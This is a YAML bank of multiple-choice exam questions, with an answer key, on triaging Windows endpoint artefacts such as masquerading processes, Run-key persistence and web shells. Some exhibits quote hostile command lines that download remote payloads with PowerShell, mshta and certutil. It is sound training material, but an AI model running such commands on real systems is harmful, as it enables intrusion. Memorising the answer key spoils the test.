@@ -1,0 +1,587 @@
+certification: ccnacbr-200-201-v1.2
+topic: 4.9.c
+questions:
+- id: ccnacbr-200-201-v1.2-4.9.c-q0001
+  difficulty: easy
+  type: single
+  question: In the exhibit, what is suspicious about the process image path?
+  exhibit: |
+    Sysmon Event ID 1 (Process Create)
+      UtcTime: 2026-12-11 08:41:12.330
+      Image: C:\Users\rkhan\AppData\Roaming\svchost.exe
+      CommandLine: "C:\Users\rkhan\AppData\Roaming\svchost.exe" -k netsvc
+      ParentImage: C:\Program Files\Microsoft Office\root\Office16\WINWORD.EXE
+      User: CORP\rkhan
+      Hashes: SHA256=9b1e44c0d2f3a6b7c8d9e0f1a2b3c4d5e6f7a8b9c0d1e2f3a4b5c6d7e8f9a0b1
+  choices:
+  - id: A
+    text: svchost.exe is a malicious program in every location and should never run on Windows systems
+    explanation: Incorrect. The genuine svchost.exe is a core Windows process.
+  - id: B
+    text: svchost.exe is running from a user's AppData folder instead of C:\Windows\System32
+    explanation: Correct. The genuine svchost.exe lives in System32; a copy in AppData is a classic masquerade.
+  - id: C
+    text: The file name is too short
+    explanation: Incorrect. Name length is irrelevant.
+  - id: D
+    text: The path uses backslashes
+    explanation: Incorrect. Windows paths use backslashes.
+  answer:
+  - B
+  explanation: Check process name against expected path, parent and signer.
+  references:
+  - https://learningcontent.cisco.com/documents/marketing/exam-topics/200-201-CCNACBR-v1.2_02July2025.pdf
+  - https://learn.microsoft.com/sysinternals/downloads/sysmon
+  - https://learn.microsoft.com/windows/win32/sysinfo/registry
+  source: original
+- id: ccnacbr-200-201-v1.2-4.9.c-q0002
+  difficulty: easy
+  type: single
+  question: Which Sysmon event ID records process creation, including the command line and parent process?
+  choices:
+  - id: A
+    text: Event ID 3, which records each new process together with its parent and hashes
+    explanation: Incorrect. Event ID 3 is Network Connection.
+  - id: B
+    text: Event ID 11
+    explanation: Incorrect. Event ID 11 is File Create.
+  - id: C
+    text: Event ID 1
+    explanation: Correct. Sysmon Event ID 1 is Process Create.
+  - id: D
+    text: Event ID 13
+    explanation: Incorrect. Event ID 13 is Registry value set.
+  answer:
+  - C
+  explanation: 'Other useful Sysmon IDs: 3 network, 7 image load, 8 CreateRemoteThread, 10 process access, 11 file create, 12-14 registry.'
+  references:
+  - https://learningcontent.cisco.com/documents/marketing/exam-topics/200-201-CCNACBR-v1.2_02July2025.pdf
+  - https://learn.microsoft.com/sysinternals/downloads/sysmon
+  - https://learn.microsoft.com/windows/win32/sysinfo/registry
+  source: original
+- id: ccnacbr-200-201-v1.2-4.9.c-q0003
+  difficulty: easy
+  type: single
+  question: Which registry key is a common persistence location that runs programs when a user logs on?
+  choices:
+  - id: A
+    text: HKLM\HARDWARE\DESCRIPTION\System, which Windows reads at logon to start user applications
+    explanation: Incorrect. This holds hardware descriptions.
+  - id: B
+    text: HKCU\Control Panel\Desktop
+    explanation: Incorrect. This holds desktop settings.
+  - id: C
+    text: HKLM\SAM
+    explanation: Incorrect. This holds account database data.
+  - id: D
+    text: HKCU\Software\Microsoft\Windows\CurrentVersion\Run
+    explanation: Correct. Values under Run start programs at user logon.
+  answer:
+  - D
+  explanation: Also check HKLM Run/RunOnce, services, scheduled tasks and WMI subscriptions.
+  references:
+  - https://learningcontent.cisco.com/documents/marketing/exam-topics/200-201-CCNACBR-v1.2_02July2025.pdf
+  - https://learn.microsoft.com/sysinternals/downloads/sysmon
+  - https://learn.microsoft.com/windows/win32/sysinfo/registry
+  source: original
+- id: ccnacbr-200-201-v1.2-4.9.c-q0004
+  difficulty: easy
+  type: single
+  question: Why is the parent process important when analysing a suspicious process?
+  choices:
+  - id: A
+    text: It shows what launched the process, revealing the infection chain
+    explanation: Correct. An unusual parent (e.g. Word launching PowerShell) indicates exploitation or malicious macros.
+  - id: B
+    text: It contains the encryption key for the child process's network traffic to the C2 server
+    explanation: Incorrect. Parent processes do not hold such keys for analysis.
+  - id: C
+    text: It identifies the IP address of the attacker
+    explanation: Incorrect. Process trees do not show remote IPs directly.
+  - id: D
+    text: It is always explorer.exe
+    explanation: Incorrect. Parents vary by how a process starts.
+  answer:
+  - A
+  explanation: Parent-child anomalies are among the highest-value endpoint detections.
+  references:
+  - https://learningcontent.cisco.com/documents/marketing/exam-topics/200-201-CCNACBR-v1.2_02July2025.pdf
+  - https://learn.microsoft.com/sysinternals/downloads/sysmon
+  - https://learn.microsoft.com/windows/win32/sysinfo/registry
+  source: original
+- id: ccnacbr-200-201-v1.2-4.9.c-q0005
+  difficulty: easy
+  type: single
+  question: Which artefact identifies a process's executable file uniquely, even if renamed?
+  choices:
+  - id: A
+    text: Its process ID, which stays the same on every system where the file is executed
+    explanation: Incorrect. PIDs are assigned at runtime and differ each time.
+  - id: B
+    text: Its file hash
+    explanation: Correct. Hashes depend on content, not name.
+  - id: C
+    text: Its window title
+    explanation: Incorrect. Window titles are easily changed.
+  - id: D
+    text: Its file name
+    explanation: Incorrect. Names are trivially changed.
+  answer:
+  - B
+  explanation: Compare hashes with known-good and threat intelligence.
+  references:
+  - https://learningcontent.cisco.com/documents/marketing/exam-topics/200-201-CCNACBR-v1.2_02July2025.pdf
+  - https://learn.microsoft.com/sysinternals/downloads/sysmon
+  - https://learn.microsoft.com/windows/win32/sysinfo/registry
+  source: original
+- id: ccnacbr-200-201-v1.2-4.9.c-q0006
+  difficulty: easy
+  type: single
+  question: Which tool from Microsoft Sysinternals logs detailed process, network, file and registry events to the Windows event log?
+  choices:
+  - id: A
+    text: Wireshark, which records process names for every captured packet by default
+    explanation: Incorrect. Wireshark captures packets, not processes.
+  - id: B
+    text: nslookup
+    explanation: Incorrect. nslookup queries DNS.
+  - id: C
+    text: Sysmon
+    explanation: Correct. System Monitor records rich endpoint telemetry based on a configuration.
+  - id: D
+    text: ipconfig
+    explanation: Incorrect. ipconfig shows IP configuration.
+  answer:
+  - C
+  explanation: Sysmon events feed SIEMs for process-level detection.
+  references:
+  - https://learningcontent.cisco.com/documents/marketing/exam-topics/200-201-CCNACBR-v1.2_02July2025.pdf
+  - https://learn.microsoft.com/sysinternals/downloads/sysmon
+  - https://learn.microsoft.com/windows/win32/sysinfo/registry
+  source: original
+- id: ccnacbr-200-201-v1.2-4.9.c-q0007
+  difficulty: medium
+  type: single
+  question: In the exhibit, which detail most strongly suggests a malicious document?
+  exhibit: |
+    Sysmon Event ID 1 (Process Create)
+      UtcTime: 2026-12-11 08:41:12.330
+      Image: C:\Users\rkhan\AppData\Roaming\svchost.exe
+      CommandLine: "C:\Users\rkhan\AppData\Roaming\svchost.exe" -k netsvc
+      ParentImage: C:\Program Files\Microsoft Office\root\Office16\WINWORD.EXE
+      User: CORP\rkhan
+      Hashes: SHA256=9b1e44c0d2f3a6b7c8d9e0f1a2b3c4d5e6f7a8b9c0d1e2f3a4b5c6d7e8f9a0b1
+  choices:
+  - id: A
+    text: The user account is CORP\rkhan, which is a domain account and therefore cannot run Word
+    explanation: Incorrect. Domain users run Office normally.
+  - id: B
+    text: The time is in UTC
+    explanation: Incorrect. Sysmon logs UTC by design.
+  - id: C
+    text: A SHA256 hash is present
+    explanation: Incorrect. Hashing is configured in Sysmon and normal.
+  - id: D
+    text: WINWORD.EXE is the parent of an executable started from AppData
+    explanation: Correct. Office applications should not launch executables from user profile folders.
+  answer:
+  - D
+  explanation: Office spawning cmd, powershell, wscript, mshta or unknown binaries is a top detection.
+  references:
+  - https://learningcontent.cisco.com/documents/marketing/exam-topics/200-201-CCNACBR-v1.2_02July2025.pdf
+  - https://learn.microsoft.com/sysinternals/downloads/sysmon
+  - https://learn.microsoft.com/windows/win32/sysinfo/registry
+  source: original
+- id: ccnacbr-200-201-v1.2-4.9.c-q0008
+  difficulty: medium
+  type: multiple
+  question: Which two registry artefacts suggest malware persistence? (Choose two.)
+  choices:
+  - id: A
+    text: A new Run key value pointing to an executable in %TEMP%
+    explanation: Correct. Programs auto-started from temp folders are suspicious.
+  - id: B
+    text: A change to the desktop wallpaper setting
+    explanation: Incorrect. Benign user customisation.
+  - id: C
+    text: A new service under HKLM\SYSTEM\CurrentControlSet\Services with ImagePath in a user folder
+    explanation: Correct. Services running from user folders are abnormal.
+  - id: D
+    text: An updated recent documents list
+    explanation: Incorrect. Normal user activity.
+  - id: E
+    text: A new printer entry
+    explanation: Incorrect. Normal configuration.
+  answer:
+  - A
+  - C
+  explanation: Sysmon events 12-14 track registry changes in configured locations.
+  references:
+  - https://learningcontent.cisco.com/documents/marketing/exam-topics/200-201-CCNACBR-v1.2_02July2025.pdf
+  - https://learn.microsoft.com/sysinternals/downloads/sysmon
+  - https://learn.microsoft.com/windows/win32/sysinfo/registry
+  source: original
+- id: ccnacbr-200-201-v1.2-4.9.c-q0009
+  difficulty: medium
+  type: single
+  question: An alert shows 'powershell.exe -nop -w hidden -enc <base64>' launched by 'wscript.exe'. What does this indicate?
+  choices:
+  - id: A
+    text: A script-based dropper running hidden, encoded PowerShell
+    explanation: Correct. wscript launching hidden encoded PowerShell is a common malware chain.
+  - id: B
+    text: A normal Windows update process started by the system scheduler at boot time
+    explanation: Incorrect. Updates do not use hidden encoded PowerShell from wscript.
+  - id: C
+    text: A user typing commands in a PowerShell window
+    explanation: Incorrect. -w hidden and -enc indicate automation.
+  - id: D
+    text: A printer driver installation
+    explanation: Incorrect. Unrelated.
+  answer:
+  - A
+  explanation: Decode the base64 (UTF-16LE) to read the command.
+  references:
+  - https://learningcontent.cisco.com/documents/marketing/exam-topics/200-201-CCNACBR-v1.2_02July2025.pdf
+  - https://learn.microsoft.com/sysinternals/downloads/sysmon
+  - https://learn.microsoft.com/windows/win32/sysinfo/registry
+  source: original
+- id: ccnacbr-200-201-v1.2-4.9.c-q0010
+  difficulty: medium
+  type: single
+  question: Which file system artefact helps determine when a malicious file was written to disk?
+  choices:
+  - id: A
+    text: The file's extension, which records the exact creation time in its last three letters
+    explanation: Incorrect. Extensions do not record time.
+  - id: B
+    text: Sysmon Event ID 11 (FileCreate) and file timestamps
+    explanation: Correct. File creation events and NTFS timestamps give a timeline (but timestamps can be altered).
+  - id: C
+    text: The DNS cache
+    explanation: Incorrect. DNS cache shows name lookups.
+  - id: D
+    text: The ARP table
+    explanation: Incorrect. The ARP table shows local MAC mappings.
+  answer:
+  - B
+  explanation: Attackers may 'timestomp' files; correlate with event logs.
+  references:
+  - https://learningcontent.cisco.com/documents/marketing/exam-topics/200-201-CCNACBR-v1.2_02July2025.pdf
+  - https://learn.microsoft.com/sysinternals/downloads/sysmon
+  - https://learn.microsoft.com/windows/win32/sysinfo/registry
+  source: original
+- id: ccnacbr-200-201-v1.2-4.9.c-q0011
+  difficulty: medium
+  type: single
+  question: A process named 'lsass.exe' has parent 'explorer.exe'. Why is this suspicious?
+  choices:
+  - id: A
+    text: lsass.exe should always be started by Microsoft Word when the user opens a document
+    explanation: Incorrect. Word does not start lsass.
+  - id: B
+    text: lsass.exe does not exist on Windows
+    explanation: Incorrect. lsass.exe is the Local Security Authority process.
+  - id: C
+    text: The real lsass.exe is started by wininit.exe at boot, not by explorer.exe
+    explanation: Correct. A wrong parent suggests a fake lsass process.
+  - id: D
+    text: explorer.exe cannot start processes
+    explanation: Incorrect. Explorer starts most user applications.
+  answer:
+  - C
+  explanation: 'Know expected parents: wininit -> services/lsass; services -> svchost; explorer -> user apps.'
+  references:
+  - https://learningcontent.cisco.com/documents/marketing/exam-topics/200-201-CCNACBR-v1.2_02July2025.pdf
+  - https://learn.microsoft.com/sysinternals/downloads/sysmon
+  - https://learn.microsoft.com/windows/win32/sysinfo/registry
+  source: original
+- id: ccnacbr-200-201-v1.2-4.9.c-q0012
+  difficulty: medium
+  type: single
+  question: Which artefact would show that a process accessed the memory of lsass.exe, a sign of credential dumping?
+  choices:
+  - id: A
+    text: Sysmon Event ID 3 (NetworkConnect), which lists the processes that read LSASS memory
+    explanation: Incorrect. Event 3 records network connections.
+  - id: B
+    text: A DHCP lease log
+    explanation: Incorrect. DHCP logs do not show process access.
+  - id: C
+    text: A proxy access log
+    explanation: Incorrect. Proxy logs show web requests.
+  - id: D
+    text: Sysmon Event ID 10 (ProcessAccess) with TargetImage lsass.exe
+    explanation: Correct. ProcessAccess events reveal handles opened to LSASS.
+  answer:
+  - D
+  explanation: Look at GrantedAccess masks and the source process (e.g. procdump, rundll32 comsvcs).
+  references:
+  - https://learningcontent.cisco.com/documents/marketing/exam-topics/200-201-CCNACBR-v1.2_02July2025.pdf
+  - https://learn.microsoft.com/sysinternals/downloads/sysmon
+  - https://learn.microsoft.com/windows/win32/sysinfo/registry
+  source: original
+- id: ccnacbr-200-201-v1.2-4.9.c-q0013
+  difficulty: medium
+  type: single
+  question: A file named 'invoice.pdf.exe' appears in a user's Downloads folder. What technique does the name use?
+  choices:
+  - id: A
+    text: A double extension to disguise an executable as a document
+    explanation: Correct. With extensions hidden, users see 'invoice.pdf'.
+  - id: B
+    text: A legitimate PDF that Windows stores with an .exe extension for faster opening
+    explanation: Incorrect. PDFs do not get .exe extensions.
+  - id: C
+    text: A compressed archive
+    explanation: Incorrect. Archives use .zip, .rar, .7z.
+  - id: D
+    text: A registry backup
+    explanation: Incorrect. Registry backups are not named like this.
+  answer:
+  - A
+  explanation: Show file extensions and block executables from download and email paths.
+  references:
+  - https://learningcontent.cisco.com/documents/marketing/exam-topics/200-201-CCNACBR-v1.2_02July2025.pdf
+  - https://learn.microsoft.com/sysinternals/downloads/sysmon
+  - https://learn.microsoft.com/windows/win32/sysinfo/registry
+  source: original
+- id: ccnacbr-200-201-v1.2-4.9.c-q0014
+  difficulty: medium
+  type: single
+  question: Which registry location is often abused to hijack program execution through 'Image File Execution Options'?
+  choices:
+  - id: A
+    text: HKCU\Software\Classes\Wallpaper, which controls which program runs at every logon
+    explanation: Incorrect. No such hijacking location exists.
+  - id: B
+    text: HKLM\SOFTWARE\Microsoft\Windows NT\CurrentVersion\Image File Execution Options
+    explanation: Correct. A 'Debugger' value there launches another program whenever the target runs.
+  - id: C
+    text: HKLM\SYSTEM\Setup
+    explanation: Incorrect. This holds setup state.
+  - id: D
+    text: HKCU\Printers
+    explanation: Incorrect. This holds printer settings.
+  answer:
+  - B
+  explanation: Accessibility tools (sethc.exe, utilman.exe) are classic IFEO targets.
+  references:
+  - https://learningcontent.cisco.com/documents/marketing/exam-topics/200-201-CCNACBR-v1.2_02July2025.pdf
+  - https://learn.microsoft.com/sysinternals/downloads/sysmon
+  - https://learn.microsoft.com/windows/win32/sysinfo/registry
+  source: original
+- id: ccnacbr-200-201-v1.2-4.9.c-q0015
+  difficulty: medium
+  type: single
+  question: Why does a process's signer (digital signature) matter in triage?
+  choices:
+  - id: A
+    text: A valid signature proves that a program can never be used maliciously by attackers
+    explanation: Incorrect. Signed tools are abused, and certificates can be stolen.
+  - id: B
+    text: The signer determines the process ID
+    explanation: Incorrect. Signatures do not affect PIDs.
+  - id: C
+    text: Unsigned or unexpectedly signed binaries in system paths are suspicious
+    explanation: Correct. Genuine Windows binaries are signed by Microsoft; mismatches indicate tampering.
+  - id: D
+    text: Signatures encrypt the process memory
+    explanation: Incorrect. Signatures do not encrypt memory.
+  answer:
+  - C
+  explanation: Signature checks reduce noise but are not proof of safety.
+  references:
+  - https://learningcontent.cisco.com/documents/marketing/exam-topics/200-201-CCNACBR-v1.2_02July2025.pdf
+  - https://learn.microsoft.com/sysinternals/downloads/sysmon
+  - https://learn.microsoft.com/windows/win32/sysinfo/registry
+  source: original
+- id: ccnacbr-200-201-v1.2-4.9.c-q0016
+  difficulty: medium
+  type: single
+  question: An alert shows a scheduled task created with the action 'C:\ProgramData\upd\upd.exe' running every 10 minutes as SYSTEM. What does this most likely indicate?
+  choices:
+  - id: A
+    text: A routine Windows Defender signature update configured by Microsoft for all computers
+    explanation: Incorrect. Defender updates use signed Microsoft paths.
+  - id: B
+    text: A user's calendar reminder
+    explanation: Incorrect. Calendar reminders do not create SYSTEM tasks.
+  - id: C
+    text: A DNS cache flush
+    explanation: Incorrect. Unrelated.
+  - id: D
+    text: Persistence with high privileges
+    explanation: Correct. A frequent SYSTEM task running an executable from ProgramData is a common persistence method.
+  answer:
+  - D
+  explanation: Check task creation events (Security 4698) and the binary's hash and signer.
+  references:
+  - https://learningcontent.cisco.com/documents/marketing/exam-topics/200-201-CCNACBR-v1.2_02July2025.pdf
+  - https://learn.microsoft.com/sysinternals/downloads/sysmon
+  - https://learn.microsoft.com/windows/win32/sysinfo/registry
+  source: original
+- id: ccnacbr-200-201-v1.2-4.9.c-q0017
+  difficulty: hard
+  type: single
+  question: Review the exhibit. Which conclusion is best supported?
+  exhibit: |
+    Parent: c:\windows\system32\inetsrv\w3wp.exe   (IIS AppPool\Shop)
+      Child: C:\Windows\System32\cmd.exe /c whoami
+      Child: C:\Windows\System32\cmd.exe /c net localgroup administrators
+      Child: C:\Windows\System32\cmd.exe /c powershell -c "iwr http://203.0.113.33/a.exe -o C:\Windows\Temp\a.exe"
+  choices:
+  - id: A
+    text: A web shell spawned a command shell that ran reconnaissance commands
+    explanation: Correct. w3wp.exe (IIS worker) should not spawn cmd.exe running whoami and net commands.
+  - id: B
+    text: An administrator logged on interactively and checked the server's group membership
+    explanation: Incorrect. An interactive admin would use explorer or a console, not w3wp as parent.
+  - id: C
+    text: A normal IIS application pool recycle
+    explanation: Incorrect. Recycling does not spawn cmd.exe with recon commands.
+  - id: D
+    text: A Windows Update installation
+    explanation: Incorrect. Updates do not run these commands from w3wp.
+  answer:
+  - A
+  explanation: Web server processes spawning shells is a key web-compromise indicator.
+  references:
+  - https://learningcontent.cisco.com/documents/marketing/exam-topics/200-201-CCNACBR-v1.2_02July2025.pdf
+  - https://learn.microsoft.com/sysinternals/downloads/sysmon
+  - https://learn.microsoft.com/windows/win32/sysinfo/registry
+  source: original
+- id: ccnacbr-200-201-v1.2-4.9.c-q0018
+  difficulty: hard
+  type: multiple
+  question: Which two process artefacts best indicate process injection into a legitimate process? (Choose two.)
+  choices:
+  - id: A
+    text: A user opening Notepad from the Start menu
+    explanation: Incorrect. Normal activity.
+  - id: B
+    text: Sysmon Event ID 8 (CreateRemoteThread) into explorer.exe from an unknown process
+    explanation: Correct. Remote thread creation into another process is a classic injection step.
+  - id: C
+    text: Windows Update writing files to the SoftwareDistribution folder
+    explanation: Incorrect. Normal activity.
+  - id: D
+    text: A legitimate process making network connections it never normally makes
+    explanation: Correct. Injected code often makes C2 connections from the host process.
+  - id: E
+    text: Explorer.exe launched at logon by userinit.exe
+    explanation: Incorrect. Normal parentage.
+  answer:
+  - B
+  - D
+  explanation: Injection hides malicious code inside trusted processes; combine thread, memory and network evidence.
+  references:
+  - https://learningcontent.cisco.com/documents/marketing/exam-topics/200-201-CCNACBR-v1.2_02July2025.pdf
+  - https://learn.microsoft.com/sysinternals/downloads/sysmon
+  - https://learn.microsoft.com/windows/win32/sysinfo/registry
+  source: original
+- id: ccnacbr-200-201-v1.2-4.9.c-q0019
+  difficulty: hard
+  type: single
+  question: Review the exhibit. What technique is shown?
+  exhibit: |
+    Sysmon Event ID 13 (Registry value set)
+      Image: C:\Windows\System32\reg.exe
+      TargetObject: HKU\S-1-5-21-...-1107\Software\Microsoft\Windows\CurrentVersion\Run\OneDriveSync
+      Details: mshta.exe http://203.0.113.61/u.hta
+  choices:
+  - id: A
+    text: A legitimate antivirus product registering its scheduled scan at logon
+    explanation: Incorrect. Security products do not load remote HTA files via mshta.
+  - id: B
+    text: Registry Run key persistence using a living-off-the-land binary to run a remote script
+    explanation: Correct. The Run value launches mshta with a remote URL at every logon.
+  - id: C
+    text: A Windows Update policy setting
+    explanation: Incorrect. Update policies live elsewhere and do not call mshta.
+  - id: D
+    text: A printer driver installation
+    explanation: Incorrect. Unrelated.
+  answer:
+  - B
+  explanation: LOLBins such as mshta, rundll32, regsvr32 and certutil are frequently abused for execution and persistence.
+  references:
+  - https://learningcontent.cisco.com/documents/marketing/exam-topics/200-201-CCNACBR-v1.2_02July2025.pdf
+  - https://learn.microsoft.com/sysinternals/downloads/sysmon
+  - https://learn.microsoft.com/windows/win32/sysinfo/registry
+  source: original
+- id: ccnacbr-200-201-v1.2-4.9.c-q0020
+  difficulty: hard
+  type: single
+  question: An analyst finds a process 'svch0st.exe' (with a zero) in C:\Windows\System32 signed by an unknown publisher. What technique and next step apply?
+  choices:
+  - id: A
+    text: A normal Windows component that Microsoft renamed in recent builds to avoid conflicts
+    explanation: Incorrect. Windows does not ship svch0st.exe.
+  - id: B
+    text: A typo in the analyst's search tool
+    explanation: Incorrect. The file exists with that name.
+  - id: C
+    text: Masquerading with a look-alike name; collect the hash, parent and network activity and isolate the host
+    explanation: Correct. Look-alike names in system folders are deliberate deception.
+  - id: D
+    text: A benign driver update
+    explanation: Incorrect. Drivers use .sys files and known signers.
+  answer:
+  - C
+  explanation: 'Masquerading detection: compare names, paths, signers and parents with baselines.'
+  references:
+  - https://learningcontent.cisco.com/documents/marketing/exam-topics/200-201-CCNACBR-v1.2_02July2025.pdf
+  - https://learn.microsoft.com/sysinternals/downloads/sysmon
+  - https://learn.microsoft.com/windows/win32/sysinfo/registry
+  source: original
+- id: ccnacbr-200-201-v1.2-4.9.c-q0021
+  difficulty: hard
+  type: single
+  question: Which statement about process command lines in alerts is most accurate?
+  choices:
+  - id: A
+    text: They are always complete and trustworthy, so no other evidence is needed to confirm what happened
+    explanation: Incorrect. Attackers can spoof or obfuscate command lines.
+  - id: B
+    text: They are never recorded by Windows
+    explanation: Incorrect. Process creation auditing and Sysmon record them.
+  - id: C
+    text: They contain the remote IP address of the attacker in every case
+    explanation: Incorrect. Not always.
+  - id: D
+    text: They reveal intent but can be obfuscated, so they should be decoded and correlated with other events
+    explanation: Correct. Encoding, escaping and environment variables hide meaning; correlation confirms it.
+  answer:
+  - D
+  explanation: Enable command-line logging (Security 4688 with command line, Sysmon 1).
+  references:
+  - https://learningcontent.cisco.com/documents/marketing/exam-topics/200-201-CCNACBR-v1.2_02July2025.pdf
+  - https://learn.microsoft.com/sysinternals/downloads/sysmon
+  - https://learn.microsoft.com/windows/win32/sysinfo/registry
+  source: original
+- id: ccnacbr-200-201-v1.2-4.9.c-q0022
+  difficulty: hard
+  type: single
+  question: A process tree shows 'outlook.exe -> excel.exe -> cmd.exe -> certutil.exe -urlcache -split -f http://203.0.113.70/p.txt C:\Users\Public\p.exe'. What is the best interpretation?
+  choices:
+  - id: A
+    text: A malicious attachment used certutil to download a payload
+    explanation: Correct. Office spawning cmd and certutil with -urlcache to fetch a file is a known download technique.
+  - id: B
+    text: Normal certificate maintenance by Excel when the user opens a signed workbook from email
+    explanation: Incorrect. Excel does not run certutil downloads.
+  - id: C
+    text: A user exporting a spreadsheet to text
+    explanation: Incorrect. The command downloads a file from the Internet.
+  - id: D
+    text: An Outlook calendar sync
+    explanation: Incorrect. Unrelated.
+  answer:
+  - A
+  explanation: Block Office child processes with attack surface reduction rules where possible.
+  references:
+  - https://learningcontent.cisco.com/documents/marketing/exam-topics/200-201-CCNACBR-v1.2_02July2025.pdf
+  - https://learn.microsoft.com/sysinternals/downloads/sysmon
+  - https://learn.microsoft.com/windows/win32/sysinfo/registry
+  source: original
